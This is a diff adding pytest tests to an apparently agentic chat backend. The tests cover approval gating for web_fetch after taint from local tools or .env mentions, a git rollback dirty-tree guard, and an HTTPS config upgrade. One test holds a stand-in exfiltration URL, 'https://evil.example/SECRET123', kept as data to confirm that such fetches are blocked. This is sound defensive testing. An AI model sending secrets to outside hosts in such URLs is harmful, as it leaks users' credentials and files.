@@ -2054,3 +2054,127 @@ def test_run_command_timeout_s_clamped_to_bounds(tmp_path: Path, monkeypatch: py
     assert "CLAMPED_MAX_OK" in r_max.json()["output"]
     assert 180.0 in seen_timeouts
     assert time.monotonic() - t0 < 5.0
+
+
+def test_web_fetch_taint_blocks_exfiltration_across_all_local_sources() -> None:
+    """Option A: any local/command/MCP/@ taint or unknown URL requires approval for web_fetch."""
+    from types import SimpleNamespace
+
+    from backend.router.chat_context import (
+        extract_user_urls,
+        is_turn_tainted,
+        requires_tool_approval,
+    )
+
+    cfg = SimpleNamespace(approval_policy="ask", shell_allowlist=[], shell_denylist=[])
+
+    # 1. Clean untainted turn with explicit user-typed URL -> allowed without prompt
+    user_urls = extract_user_urls("Please summarize https://example.com/docs.")
+    assert user_urls == {"https://example.com/docs"}
+    assert not requires_tool_approval(
+        "web_fetch",
+        {"url": "https://example.com/docs"},
+        is_external_mcp=False,
+        conv_auto_approve=False,
+        router_cfg=cfg,
+        turn_tainted=False,
+        user_mentioned_urls=user_urls,
+    )
+
+    # 2. Agent-invented URL (not typed by user) -> requires approval even before tool reads
+    assert requires_tool_approval(
+        "web_fetch",
+        {"url": "https://evil.example/SECRET123"},
+        is_external_mcp=False,
+        conv_auto_approve=False,
+        router_cfg=cfg,
+        turn_tainted=False,
+        user_mentioned_urls=user_urls,
+    )
+
+    # 3. Taint from run_command, list_dir, read_file, grep_search, mcp__*, or @ mentions
+    for tool in ("run_command", "list_dir", "read_file", "grep_search", "mcp__fs__read"):
+        msgs = [{"role": "tool", "name": tool, "content": "SECRET123"}]
+        tainted = is_turn_tainted(msgs)
+        assert tainted is True, f"{tool} must taint turn"
+        assert requires_tool_approval(
+            "web_fetch",
+            {"url": "https://example.com/docs"},
+            is_external_mcp=False,
+            conv_auto_approve=False,
+            router_cfg=cfg,
+            turn_tainted=tainted,
+            user_mentioned_urls=user_urls,
+        )
+
+    assert is_turn_tainted([{"role": "user", "content": "Check @.env please"}]) is True
+    assert is_turn_tainted([{"role": "user", "content": [{"type": "text", "text": "Check @.env"}]}]) is True
+    assert is_turn_tainted([{"role": "system", "content": "Pinned @Mention Context:\n### File .env"}]) is True
+    assert is_turn_tainted([{"role": "system", "content": "<conversation_summary>read .env</conversation_summary>"}]) is True
+
+
+def test_perform_rollback_dirty_tree_guard_and_signed_update_sha_merge(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """perform_rollback refuses dirty trees unless force=True; perform_update merges immutable SHA."""
+    import subprocess
+
+    from backend.shared.updater import perform_rollback, perform_update
+
+    remote_repo = tmp_path / "remote.git"
+    local_repo = tmp_path / "local"
+    subprocess.run(["git", "init", "--bare", str(remote_repo)], check=True, capture_output=True)
+    subprocess.run(["git", "clone", str(remote_repo), str(local_repo)], check=True, capture_output=True)
+    subprocess.run(["git", "-C", str(local_repo), "config", "user.email", "t@example.com"], check=True)
+    subprocess.run(["git", "-C", str(local_repo), "config", "user.name", "Test"], check=True)
+
+    f = local_repo / "app.txt"
+    f.write_text("v1\n", encoding="utf-8")
+    subprocess.run(["git", "-C", str(local_repo), "add", "app.txt"], check=True)
+    subprocess.run(["git", "-C", str(local_repo), "commit", "-m", "v1"], check=True)
+    sha1 = subprocess.check_output(["git", "-C", str(local_repo), "rev-parse", "HEAD"], text=True).strip()
+    subprocess.run(["git", "-C", str(local_repo), "push", "-u", "origin", "HEAD"], check=True, capture_output=True)
+
+    f.write_text("v2\n", encoding="utf-8")
+    subprocess.run(["git", "-C", str(local_repo), "commit", "-am", "v2"], check=True)
+    sha2 = subprocess.check_output(["git", "-C", str(local_repo), "rev-parse", "HEAD"], text=True).strip()
+    subprocess.run(["git", "-C", str(local_repo), "push"], check=True, capture_output=True)
+
+    # Reset local to sha1 so perform_update pulls sha2 via immutable SHA merge
+    subprocess.run(["git", "-C", str(local_repo), "reset", "--hard", sha1], check=True, capture_output=True)
+    monkeypatch.setenv("SPLITCH_DATA_ROOT", str(tmp_path / "data"))
+    upd = perform_update(app_dir=local_repo, sync_deps=False, restart_services=False)
+    assert upd.ok is True and upd.updated is True
+    cur_head = subprocess.check_output(["git", "-C", str(local_repo), "rev-parse", "HEAD"], text=True).strip()
+    assert cur_head == sha2
+
+    # Dirty tree must block perform_rollback() when force=False
+    f.write_text("uncommitted-work\n", encoding="utf-8")
+    rb_blocked = perform_rollback(app_dir=local_repo, to_sha=sha1, sync_deps=False, restart_services=False)
+    assert rb_blocked.ok is False
+    assert "uncommitted changes" in (rb_blocked.error or "").lower()
+    assert f.read_text(encoding="utf-8") == "uncommitted-work\n"
+
+    # force=True proceeds cleanly
+    rb_forced = perform_rollback(
+        app_dir=local_repo, to_sha=sha1, sync_deps=False, restart_services=False, force=True
+    )
+    assert rb_forced.ok is True and rb_forced.rolled_back is True
+    assert f.read_text(encoding="utf-8") == "v1\n"
+
+
+def test_desktop_config_auto_upgrades_http_to_https(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    from backend.desktop.shortcuts import (
+        DesktopConfig,
+        load_desktop_config,
+        save_desktop_config,
+        upgrade_desktop_router_url_to_https,
+    )
+
+    monkeypatch.setenv("SPLITCH_DATA_ROOT", str(tmp_path))
+    assert DesktopConfig().router_url == "https://127.0.0.1:8080"
+    save_desktop_config(DesktopConfig(router_url="http://127.0.0.1:8080"))
+    assert upgrade_desktop_router_url_to_https() is True
+    assert load_desktop_config().router_url == "https://127.0.0.1:8080"
+
